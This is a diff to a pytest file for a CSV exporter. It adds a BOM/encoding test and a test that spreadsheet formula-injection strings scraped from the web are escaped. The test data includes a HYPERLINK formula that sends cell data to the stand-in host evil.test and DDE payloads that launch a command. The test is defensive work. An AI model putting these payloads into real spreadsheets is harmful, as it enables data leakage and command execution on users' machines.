@@ -27,7 +27,7 @@ def test_csv(tmp_path):
     path = tmp_path / "out" / "items.csv"
     with open_exporter(path, FIELDS) as out:
         out.write_all(ITEMS)
-    rows = list(csv.DictReader(io.StringIO(path.read_text(encoding="utf-8"))))
+    rows = list(csv.DictReader(io.StringIO(path.read_text(encoding="utf-8-sig"))))
     assert rows[0] == {
         "title": "Café ☕",
         "price": "3.5",
@@ -38,6 +38,43 @@ def test_csv(tmp_path):
     assert rows[1]["price"] == ""
     assert rows[1]["in_stock"] == "false"
     assert out.count == 2
+
+
+def test_excel_can_tell_that_a_csv_is_utf_8(tmp_path):
+    for name, raw, start in (("a.csv", False, b"\xef\xbb\xbfprice"), ("b.csv", True, b"price")):
+        with open_exporter(tmp_path / name, ["price"], raw_csv=raw) as out:
+            out.write({"price": "£5 کتاب"})
+        content = (tmp_path / name).read_bytes()
+        assert content.startswith(start)
+        assert "£5 کتاب".encode() in content
+
+
+@pytest.mark.parametrize(
+    ("scraped", "safe"),
+    [
+        ('=HYPERLINK("http://evil.test?"&A1,"Click")', False),
+        ("@SUM(A1:A9)", False),
+        ("+1+cmd|' /C calc'!A0", False),
+        ("-2+3+cmd|' /C calc'!A0", False),
+        ("\t=1+1", False),
+        ("- Free returns", False),
+        ("+92 (300) 123-4567", True),
+        ("-20%", True),
+        ("-", True),
+        ("a=b", True),
+        ("", True),
+        (-5, True),
+        (-5.5, True),
+    ],
+)
+def test_scraped_text_cannot_run_in_a_spreadsheet(scraped, safe):
+    for raw in (False, True):
+        buffer = io.StringIO()
+        with CSVExporter(buffer, ["a", "b"], raw=raw) as out:
+            out.write({"a": scraped, "b": "x"})
+        buffer.seek(0)
+        cell = next(csv.DictReader(buffer))["a"]
+        assert cell == (str(scraped) if safe or raw else f"'{scraped}")
 
 
 def test_csv_ignores_unknown_keys():
@@ -144,7 +181,7 @@ def test_explicit_format_wins(tmp_path):
     path = tmp_path / "data.txt"
     with open_exporter(path, ["a"], fmt="csv") as out:
         out.write({"a": 1})
-    assert path.read_text().splitlines() == ["a", "1"]
+    assert path.read_text(encoding="utf-8-sig").splitlines() == ["a", "1"]
 
 
 def test_sqlite_needs_a_file():
